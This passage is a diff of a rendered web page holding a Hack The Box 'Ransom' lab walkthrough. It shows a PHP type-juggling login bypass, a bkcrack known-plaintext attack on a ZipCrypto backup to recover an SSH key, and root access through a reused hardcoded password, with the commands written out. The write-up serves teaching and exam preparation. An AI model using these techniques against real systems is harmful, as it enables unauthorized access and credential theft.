+<li>We set <code>Content-Type: application/json</code>: this tells Laravel to parse the body as JSON</li>
+<li>Laravel's request object reads <code class="article-code-short">password</code> from the JSON body</li>
+<li>PHP compares: <code>true == "UHC-March-Global-PW!"</code> → <code class="article-code-short">true</code></li>
 <li>Server returns: <code>"Login Successful"</code></li>
 </ol>
 
@@ -164,7 +164,7 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 
 <p>This is the core of type juggling attacks: <strong>don't just try different values - try different data types</strong>.</p>
 
-<pre tabindex="0" aria-label="Code or terminal block 11"><code>Login Successful
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 11"><span class="article-code-toolbar" data-language="text"></span><code>Login Successful
 </code></pre>
 <hr>
 <h2 id="step-5-authenticated-session-and-file-download">Step 5: Authenticated Session &amp; File Download</h2>
@@ -176,7 +176,7 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
 <li>Use the now-authenticated session to browse the app</li>
 </ol>
 
-<pre tabindex="0" aria-label="bash code or terminal block 12"><code class="language-bash" data-language="bash"># Step 1: Get the session cookie
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 12"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Step 1: Get the session cookie
 curl -s -c /tmp/cookies.txt http://10.129.227.93/login &gt; /dev/null
 
 # Step 2: Authenticate using the bypass
@@ -190,17 +190,17 @@ grep -oP 'href="[^"]*"' /tmp/page.html
 </code></pre>
 
 <ul>
-<li><code>-c /tmp/cookies.txt</code> saves cookies to a file</li>
-<li><code>-b /tmp/cookies.txt</code> sends those saved cookies with each request</li>
+<li><code><span class="whole-word">-c</span> /tmp/cookies.txt</code> saves cookies to a file</li>
+<li><code><span class="whole-word">-b</span> /tmp/cookies.txt</code> sends those saved cookies with each request</li>
 <li>This simulates what a browser does automatically - maintaining session state</li>
 </ul>
 
 <p>Two interesting links on the authenticated page:</p>
-<pre tabindex="0" aria-label="Code or terminal block 13"><code>href="/uploaded-file-3422.zip"
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 13"><span class="article-code-toolbar" data-language="text"></span><code>href="/uploaded-file-3422.zip"
 href="/user.txt"
 </code></pre>
 <h3 id="download-both-files">Download both files</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 14"><code class="language-bash" data-language="bash"># Grab the user flag
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 14"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Grab the user flag
 curl -s -b /tmp/cookies.txt http://10.129.227.93/user.txt
 
 # Grab the encrypted zip
@@ -211,12 +211,12 @@ curl -s -b /tmp/cookies.txt http://10.129.227.93/uploaded-file-3422.zip \
 <hr>
 <h2 id="step-6-analyzing-the-encrypted-zip">Step 6: Analyzing the Encrypted ZIP</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 15"><code class="language-bash" data-language="bash">7z l -slt /tmp/uploaded-file-3422.zip
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 15"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">7z l -slt /tmp/uploaded-file-3422.zip
 </code></pre>
 
-<p>Before trying to crack a password-protected file, understand <strong>what type of encryption</strong> it uses. <code>7z l -slt</code> lists files with full technical metadata including the encryption method.</p>
+<p>Before trying to crack a password-protected file, understand <strong>what type of encryption</strong> it uses. <code>7z l <span class="whole-word">-slt</span></code> lists files with full technical metadata including the encryption method.</p>
 <p>Key output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 16"><code>Method = ZipCrypto Deflate
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 16"><span class="article-code-toolbar" data-language="text"></span><code>Method = ZipCrypto Deflate
 CRC = 6CE3189B
 </code></pre>
 <h3 id="zip-encryption-details">ZIP encryption details</h3>
@@ -226,8 +226,8 @@ CRC = 6CE3189B
 <li><strong>ZipCrypto</strong>: Legacy, from the 1990s - <strong>vulnerable to known-plaintext attack</strong></li>
 </ul>
 <p>ZipCrypto is broken. If you know the exact content of <strong>any one file</strong> inside the zip, you can recover the internal encryption keys and decrypt the entire archive - no password needed.</p>
-<p>The archive contains <code>.bash_logout</code> - a standard Ubuntu file that is almost never changed. The CRC32 value (<code>6CE3189B</code>) is a checksum of the decrypted file. We can verify our local copy matches:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 17"><code class="language-bash" data-language="bash">python3 -c "
+<p>The archive contains <code>.bash_logout</code> - a standard Ubuntu file that is almost never changed. The CRC32 value (<code class="article-code-short">6CE3189B</code>) is a checksum of the decrypted file. We can verify our local copy matches:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 17"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">python3 -c "
 import binascii
 with open('/home/kali/.bash_logout', 'rb') as f:
     data = f.read()
@@ -236,7 +236,7 @@ print('CRC32:', hex(binascii.crc32(data) &amp; 0xFFFFFFFF))
 "
 </code></pre>
 <p>Output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 18"><code>Size: 220
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 18"><span class="article-code-toolbar" data-language="text"></span><code>Size: 220
 CRC32: 0x6ce3189b
 </code></pre>
 <p><strong>Perfect match.</strong> Our local <code>.bash_logout</code> is identical to the one in the encrypted zip. We have our known plaintext.</p>
@@ -246,19 +246,19 @@ CRC32: 0x6ce3189b
 <hr>
 <h2 id="step-7-known-plaintext-attack-with-bkcrack">Step 7: Known-Plaintext Attack with bkcrack</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 19"><code class="language-bash" data-language="bash"># Create an unencrypted zip with our known plaintext file
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 19"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Create an unencrypted zip with our known plaintext file
 cd /tmp &amp;&amp; zip plain.zip bash_logout
 
 # Run the known-plaintext attack
 bkcrack -C /tmp/uploaded-file-3422.zip -c .bash_logout -P /tmp/plain.zip -p bash_logout
 </code></pre>
 
-<p><code>bkcrack</code> implements the Biham-Kocher known-plaintext attack against ZipCrypto. It needs:</p>
+<p><code class="article-code-short">bkcrack</code> implements the Biham-Kocher known-plaintext attack against ZipCrypto. It needs:</p>
 <ul>
-<li><code>-C</code> : the encrypted zip (the target)</li>
-<li><code>-c</code> : the name of the known file <strong>inside</strong> the encrypted zip</li>
-<li><code>-P</code> : an unencrypted zip containing our copy of that file</li>
-<li><code>-p</code> : the name of our copy inside the unencrypted zip</li>
+<li><code class="article-code-short">-C</code>: the encrypted zip (the target)</li>
+<li><code class="article-code-short">-c</code>: the name of the known file <strong>inside</strong> the encrypted zip</li>
+<li><code class="article-code-short">-P</code>: an unencrypted zip containing our copy of that file</li>
+<li><code class="article-code-short">-p</code>: the name of our copy inside the unencrypted zip</li>
 </ul>
 <p>The attack works by:</p>
 <ol>
@@ -268,7 +268,7 @@ bkcrack -C /tmp/uploaded-file-3422.zip -c .bash_logout -P /tmp/plain.zip -p bash
 </ol>
 <p>This typically takes 1-3 minutes. The math involves reducing 2^96 possible states down to a tractable search space using the known bytes.</p>
 
-<pre tabindex="0" aria-label="Code or terminal block 20"><code>Keys: 7b549874 ebc25ec5 7e465e18
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 20"><span class="article-code-toolbar" data-language="text"></span><code>Keys: 7b549874 ebc25ec5 7e465e18
 </code></pre>
 
 
@@ -276,7 +276,7 @@ bkcrack -C /tmp/uploaded-file-3422.zip -c .bash_logout -P /tmp/plain.zip -p bash
 <hr>
 <h2 id="step-8-unlocking-the-zip-and-extracting-the-ssh-key">Step 8: Unlocking the ZIP &amp; Extracting the SSH Key</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 21"><code class="language-bash" data-language="bash"># Use the recovered keys to create a new zip with a known password
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 21"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash"># Use the recovered keys to create a new zip with a known password
 bkcrack -C /tmp/uploaded-file-3422.zip -k 7b549874 ebc25ec5 7e465e18 \
   -U /tmp/unlocked.zip pass
 
@@ -284,31 +284,31 @@ bkcrack -C /tmp/uploaded-file-3422.zip -k 7b549874 ebc25ec5 7e465e18 \
 unzip -P pass /tmp/unlocked.zip -d /tmp/unzipped/
 </code></pre>
 
-<p>The recovered keys let <code>bkcrack</code> re-encrypt the archive with any password we choose. We pick <code>pass</code> - simple and memorable. Then we extract normally.</p>
+<p>The recovered keys let <code class="article-code-short">bkcrack</code> re-encrypt the archive with any password we choose. We pick <code class="article-code-short">pass</code> - simple and memorable. Then we extract normally.</p>
 
-<pre tabindex="0" aria-label="Code or terminal block 22"><code>/tmp/unzipped/.ssh/id_rsa      ← private SSH key
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 22"><span class="article-code-toolbar" data-language="text"></span><code>/tmp/unzipped/.ssh/id_rsa      ← private SSH key
 /tmp/unzipped/.ssh/id_rsa.pub  ← public key (shows username: htb@ransom)
 </code></pre>
-<p>The public key ends with <code>htb@ransom</code> - this tells us the username is <code>htb</code>.</p>
+<p>The public key ends with <code>htb@ransom</code> - this tells us the username is <code class="article-code-short">htb</code>.</p>
 <hr>
 <h2 id="step-9-ssh-access-as-htb">Step 9: SSH Access as htb</h2>
 
-<pre tabindex="0" aria-label="bash code or terminal block 23"><code class="language-bash" data-language="bash">ssh -i /tmp/unzipped/.ssh/id_rsa htb@10.129.227.93
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 23"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ssh -i /tmp/unzipped/.ssh/id_rsa htb@10.129.227.93
 </code></pre>
 
-<p>SSH key authentication uses asymmetric cryptography. The private key (<code>id_rsa</code>) proves identity without a password. Since the public key (<code>id_rsa.pub</code>) is in the user's <code>~/.ssh/authorized_keys</code>, the server accepts our private key as proof we are that user.</p>
+<p>SSH key authentication uses asymmetric cryptography. The private key (<code class="article-code-short">id_rsa</code>) proves identity without a password. Since the public key (<code>id_rsa.pub</code>) is in the user's <code>~/.ssh/authorized_keys</code>, the server accepts our private key as proof we are that user.</p>
 
 <p>"The zip contained the user's entire home directory - including their SSH keys. They backed up their home dir and served it through a web app with weak encryption. Now I have their private key and can impersonate them."</p>
 
 
-<pre tabindex="0" aria-label="Code or terminal block 24"><code>htb@ransom:~$ id
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 24"><span class="article-code-toolbar" data-language="text"></span><code>htb@ransom:~$ id
 uid=1000(htb) gid=1000(htb) groups=1000(htb),4(adm),24(cdrom),27(sudo),30(dip),46(plugdev),116(lxd)
 </code></pre>
 <p>We're in. Now we escalate.</p>
 <hr>
 <h2 id="step-10-privilege-escalation-to-root">Step 10: Privilege Escalation to Root</h2>
 <h3 id="enumeration-approach">Enumeration approach</h3>
-<p>Once you have a shell, resist the urge to randomly run <code>sudo -l</code> and <code>linpeas</code> immediately. <strong>Think about what you already know:</strong></p>
+<p>Once you have a shell, resist the urge to randomly run <code class="article-code-short">sudo -l</code> and <code class="article-code-short">linpeas</code> immediately. <strong>Think about what you already know:</strong></p>
 <ul>
 <li>This is a Laravel web application</li>
 <li>The login had a hardcoded password comparison in the source code</li>
@@ -316,20 +316,20 @@ uid=1000(htb) gid=1000(htb) groups=1000(htb),4(adm),24(cdrom),27(sudo),30(dip),4
 </ul>
 
 <p>Find the authentication controller and read the source:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 25"><code class="language-bash" data-language="bash">cat /srv/prod/app/Http/Controllers/AuthController.php
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 25"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /srv/prod/app/Http/Controllers/AuthController.php
 </code></pre>
 <h3 id="what-we-find">What we find</h3>
-<pre tabindex="0" aria-label="php code or terminal block 26"><code class="language-php" data-language="php">if ($request-&gt;get('password') == "UHC-March-Global-PW!") {
+<pre data-code-bar role="group" tabindex="0" aria-label="php code, block 26"><span class="article-code-toolbar" data-language="php"></span><code class="language-php" data-language="php">if ($request-&gt;get('password') == "UHC-March-Global-PW!") {
     session(['loggedin' =&gt; True]);
     return "Login Successful";
 }
 </code></pre>
-<p>The password <code>REDACTED</code> is hardcoded in the source. Developers often reuse passwords. Try it for root:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 27"><code class="language-bash" data-language="bash">su -
+<p>The password <code class="article-code-short">REDACTED</code> is hardcoded in the source. Developers often reuse passwords. Try it for root:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 27"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">su -
 # Password: REDACTED
 </code></pre>
 
-<pre tabindex="0" aria-label="Code or terminal block 28"><code>root@ransom:~# id
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 28"><span class="article-code-toolbar" data-language="text"></span><code>root@ransom:~# id
 uid=0(root) gid=0(root) groups=0(root)
 
 root@ransom:~# cat /root/root.txt
@@ -340,13 +340,13 @@ e3b5c[redacted]e0f4c68f
 
 <hr>
 <h2 id="key-lessons">Key Lessons</h2>
-<h3 id="1-read-source-code-js-before-attacking-a-login">1. read source code / JS before attacking a login</h3>
+<h3 id="1-read-source-code-js-before-attacking-a-login">1. Read source code / JS before attacking a login</h3>
 <p>The JavaScript told us exactly how the login worked - a GET request with a password parameter. Without reading it, we'd waste time on SQLi and brute force.</p>
 <h3 id="2-data-type-matters-as-much-as-data-value">2. Data type matters as much as data value</h3>
-<p>The type juggling bypass worked not because we found the right password - we changed the <strong>type</strong> of what we sent. <code>true</code> bypassed the check entirely. In PHP (and other weakly typed languages), <code>==</code> compares loosely - always look for type confusion opportunities.</p>
+<p>The type juggling bypass worked not because we found the right password - we changed the <strong>type</strong> of what we sent. <code class="article-code-short">true</code> bypassed the check entirely. In PHP (and other weakly typed languages), <code class="article-code-short">==</code> compares loosely - always look for type confusion opportunities.</p>
 <h3 id="3-legacy-encryption-is-often-just-theater">3. Legacy encryption is often just theater</h3>
 <p>ZipCrypto encryption provides a false sense of security. The moment you see <code>Method = ZipCrypto</code> in a zip file, treat it as effectively unencrypted if you have any known plaintext. Modern tools like bkcrack make this trivial.</p>
-<h3 id="4-home-directory-backups-are-useful-sources">4. Home directory backups are useful sources</h3>
+<h3 id="4-home-directory-backups-are-a-useful-source">4. Home directory backups are a useful source</h3>
 <p>If an application serves a user's home directory backup, that zip contains:</p>
 <ul>
 <li>SSH keys</li>
@@ -356,12 +356,12 @@ e3b5c[redacted]e0f4c68f
 Always enumerate every file in such archives.</li>
 </ul>
 <h3 id="5-hardcoded-credentials-get-reused">5. Hardcoded credentials get reused</h3>
-<p>The password in the PHP source was the root password. try every credential you find against every authentication point: <code>su</code>, <code>sudo</code>, SSH for other users, database logins, etc.</p>
+<p>The password in the PHP source was the root password. Try every credential you find against every authentication point: <code class="article-code-short">su</code>, <code class="article-code-short">sudo</code>, SSH for other users, database logins, etc.</p>
 <h3 id="6-enumeration-order-matters">6. Enumeration order matters</h3>
 <p>We went: web app → auth bypass → download files → crack zip → SSH → read source → su root. Each step gave us exactly what we needed for the next. This is why methodology beats random tool-running.</p>
 <hr>
 <h2 id="full-attack-chain-summary">Full Attack Chain Summary</h2>
-<pre tabindex="0" aria-label="Code or terminal block 29"><code>nmap (ports 22, 80)
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 29"><span class="article-code-toolbar" data-language="text"></span><code>nmap (ports 22, 80)
     └─&gt; Web app on port 80 - Laravel, redirects to /login
             └─&gt; Read JS source - login is GET /api/login?password=REDACTED
                     └─&gt; Send JSON {"password": true} - PHP type juggling bypass
@@ -372,23 +372,23 @@ Always enumerate every file in such archives.</li>
                                                             └─&gt; SSH as htb
                                                                     └─&gt; AuthController.php → hardcoded password
                                                                             └─&gt; su - root → root.txt
-</code></pre>14:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L29",null,{"headings":[{"id":"attack-chain","label":"Attack chain"},{"id":"step-1-port-scanning","label":"Step 1: Port Scanning"},{"id":"step-2-service-enumeration","label":"Step 2: Service Enumeration"},{"id":"step-3-web-reconnaissance","label":"Step 3: Web Reconnaissance"},{"id":"step-4-login-bypass-php-type-juggling","label":"Step 4: Login Bypass (PHP Type Juggling)"},{"id":"step-5-authenticated-session-and-file-download","label":"Step 5: Authenticated Session & File Download"},{"id":"step-6-analyzing-the-encrypted-zip","label":"Step 6: Analyzing the Encrypted ZIP"},{"id":"step-7-known-plaintext-attack-with-bkcrack","label":"Step 7: Known-Plaintext Attack with bkcrack"},{"id":"step-8-unlocking-the-zip-and-extracting-the-ssh-key","label":"Step 8: Unlocking the ZIP & Extracting the SSH Key"},{"id":"step-9-ssh-access-as-htb","label":"Step 9: SSH Access as htb"},{"id":"step-10-privilege-escalation-to-root","label":"Step 10: Privilege Escalation to Root"},{"id":"key-lessons","label":"Key Lessons"},{"id":"full-attack-chain-summary","label":"Full Attack Chain Summary"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/6b1d02536f677f09f853ea8c29739182b0b2c0c1/HTB-Ransom.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit 6b1d02536f67",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"3 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2a"}}]]}]
-15:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-16:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-2b:T563,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/#article","headline":"Hack The Box: Ransom Walkthrough","description":"A JSON boolean bypassed the Laravel login, a known-plaintext attack on the downloaded ZipCrypto backup recovered htb's SSH key, and the hardcoded application password in source also authenticated as root.","url":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/","datePublished":"2026-06-11T12:00:34.000Z","dateModified":"2026-06-11T12:00:34.000Z","wordCount":1943,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/6b1d02536f677f09f853ea8c29739182b0b2c0c1/HTB-Ransom.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-ransom-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Ransom Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-ransom-walkthrough/"}]}]}17:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2b"}}]
-18:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next"}]
-19:["$","$L2c",null,{"children":["$","$1f",null,{"name":"Next.MetadataOutlet","children":"$@2d"}]}]
-20:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
-21:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
-22:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
-23:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
-24:["$","$L2e","40",{}]
-27:true
+</code></pre>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L27",null,{"children":["$","$L29",null,{"headings":[{"id":"attack-chain","label":"Attack chain"},{"id":"step-1-port-scanning","label":"Step 1: Port Scanning"},{"id":"step-2-service-enumeration","label":"Step 2: Service Enumeration"},{"id":"step-3-web-reconnaissance","label":"Step 3: Web Reconnaissance"},{"id":"step-4-login-bypass-php-type-juggling","label":"Step 4: Login Bypass (PHP Type Juggling)"},{"id":"step-5-authenticated-session-and-file-download","label":"Step 5: Authenticated Session & File Download"},{"id":"step-6-analyzing-the-encrypted-zip","label":"Step 6: Analyzing the Encrypted ZIP"},{"id":"step-7-known-plaintext-attack-with-bkcrack","label":"Step 7: Known-Plaintext Attack with bkcrack"},{"id":"step-8-unlocking-the-zip-and-extracting-the-ssh-key","label":"Step 8: Unlocking the ZIP & Extracting the SSH Key"},{"id":"step-9-ssh-access-as-htb","label":"Step 9: SSH Access as htb"},{"id":"step-10-privilege-escalation-to-root","label":"Step 10: Privilege Escalation to Root"},{"id":"key-lessons","label":"Key Lessons"},{"id":"full-attack-chain-summary","label":"Full Attack Chain Summary"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/6b1d02536f677f09f853ea8c29739182b0b2c0c1/HTB-Ransom.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$2","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit 6b1d02536f67",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"3 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2a"}}]]}]
+14:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-finder",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":["Retired Hack The Box walkthroughs",[]]}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-ready-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-ready-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Ready Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-redcross-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-redcross-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: RedCross Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
